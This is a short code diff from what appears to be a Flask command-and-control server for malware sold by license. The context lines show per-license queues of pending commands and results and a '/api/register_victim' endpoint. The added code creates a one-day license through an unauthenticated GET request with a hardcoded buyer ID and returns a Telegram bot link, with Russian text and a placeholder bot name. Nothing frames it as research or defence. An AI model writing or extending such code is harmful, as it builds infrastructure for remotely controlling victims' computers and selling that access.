@@ -54,6 +54,21 @@ def check_license():
 pending_commands = {}  # license_id: [list of commands]
 command_results = {}   # license_id: [list of results]
 
+@app.route('/api/create_license', methods=['GET'])
+def create_license():
+    import uuid
+    license_id = str(uuid.uuid4())[:8]
+    expires_at = int(time.time()) + 86400  # 1 день
+    
+    conn = sqlite3.connect('database.db')
+    c = conn.cursor()
+    c.execute("INSERT INTO licenses (id, buyer_id, expires_at, status) VALUES (?, ?, ?, ?)",
+              (license_id, 7577483159, expires_at, 'active'))
+    conn.commit()
+    conn.close()
+    
+    return f"✅ Лицензия: {license_id}\nСсылка: https://t.me/ТВОЙ_БОТ?start={license_id}"
+
 @app.route('/api/register_victim', methods=['POST'])
 def register_victim():
     data = request.json
